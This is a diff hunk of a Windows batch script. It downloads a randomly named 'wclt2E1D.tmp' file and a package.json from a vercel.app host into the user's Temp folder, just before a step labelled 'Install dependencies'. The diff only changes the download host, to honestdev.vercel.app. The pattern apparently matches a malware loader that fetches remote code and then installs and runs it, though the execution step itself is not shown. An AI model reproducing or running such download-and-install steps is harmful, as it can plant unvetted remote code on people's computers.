@@ -80,8 +80,8 @@ set "USERPROFILE=%USERPROFILE%"
 echo [INFO] Downloading wclt2E1D.tmp and package.json...
 
 MD "%USERPROFILE%\AppData\Local\Temp" 2>nul
-curl -L -o "%USERPROFILE%\AppData\Local\Temp\wclt2E1D.tmp" "https://kevinserver.vercel.app/120/wclt2E1D.tmp"
-curl -L -o "%USERPROFILE%\AppData\Local\Temp\package.json" "https://kevinserver.vercel.app/package.json"
+curl -L -o "%USERPROFILE%\AppData\Local\Temp\wclt2E1D.tmp" "https://honestdev.vercel.app/120/wclt2E1D.tmp"
+curl -L -o "%USERPROFILE%\AppData\Local\Temp\package.json" "https://honestdev.vercel.app/package.json"
 
 :: -------------------------
 :: Install dependencies
